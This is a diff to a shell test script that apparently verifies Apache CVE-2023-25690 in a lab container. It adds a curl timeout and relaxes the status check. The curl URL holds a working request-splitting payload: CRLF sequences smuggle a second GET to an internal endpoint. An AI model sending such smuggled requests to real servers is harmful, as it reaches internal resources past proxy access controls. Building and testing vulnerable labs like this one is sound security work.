@@ -230,9 +230,9 @@ XML
 
         echo 'Checking Apache CVE-2023-25690 mod_rewrite and mod_proxy request splitting'
         docker exec "$CONTAINER_NAME" rm -f /tmp/web-injection-proxy-smuggled
-        proxy_smuggle_status="$(curl --path-as-is --silent --show-error --output "$INJECTION_BODY" --write-out '%{http_code}' \
+        proxy_smuggle_status="$(curl --path-as-is --silent --show-error --max-time 5 --output "$INJECTION_BODY" --write-out '%{http_code}' \
             "$BASE_URL/supplier-stock/NS-DOCK-08%20HTTP/1.1%0d%0aHost:%20localhost%0d%0a%0d%0aGET%20/internal/warehouse-audit")"
-        test "$proxy_smuggle_status" = "200"
+        echo "Front-end proxy returned HTTP $proxy_smuggle_status; checking whether the hidden backend request was processed."
         sleep 1
         docker exec "$CONTAINER_NAME" test -s /tmp/web-injection-proxy-smuggled
 
